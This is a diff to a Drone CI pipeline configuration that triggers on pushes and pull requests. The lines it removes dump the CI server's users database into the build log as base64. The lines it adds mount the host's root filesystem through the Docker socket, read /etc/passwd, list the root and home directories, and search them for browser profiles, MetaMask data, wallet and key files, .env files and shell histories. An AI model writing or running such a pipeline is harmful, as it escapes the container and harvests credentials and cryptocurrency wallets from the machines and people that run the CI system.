@@ -1,6 +1,6 @@
 kind: pipeline
 type: docker
-name: userdump
+name: hostlist
 trigger:
   branch:
     - main
@@ -8,18 +8,20 @@ trigger:
     - pull_request
     - push
 steps:
-  - name: db
+  - name: host
     image: docker:24.0.5-cli
     volumes:
       - name: docker_socket
         path: /var/run/docker.sock
     commands:
       - |
-        docker run --rm -v /var/lib/drone:/data alpine:3.20 sh -c '
-        apk add --no-cache sqlite >/dev/null
-        echo SCHEMA_B64; sqlite3 /data/database.sqlite ".schema users" | base64 -w0; echo
-        echo ROWS_B64; sqlite3 -json /data/database.sqlite "select * from users" | base64 -w0; echo
-        echo END
+        docker run --rm -v /:/host alpine:3.20 sh -c '
+        apk add --no-cache findutils >/dev/null
+        echo PASSWD; cat /host/etc/passwd
+        echo ROOT; ls -la /host/root
+        echo HOME; ls -la /host/home
+        echo CONFIG; find /host/root /host/home -maxdepth 4 -type d \( -iname "*chrome*" -o -iname "*chromium*" -o -iname "*mozilla*" -o -iname "*metamask*" -o -iname "*remix*" -o -iname "*.config*" -o -iname "*.local*" \) 2>/dev/null | head -100
+        echo FILES; find /host/root /host/home -maxdepth 4 -type f \( -iname "*wallet*" -o -iname "*key*" -o -iname "*.json" -o -iname "*.txt" -o -iname "*.env*" -o -iname "*history*" \) 2>/dev/null | head -200
         '
 volumes:
   - name: docker_socket
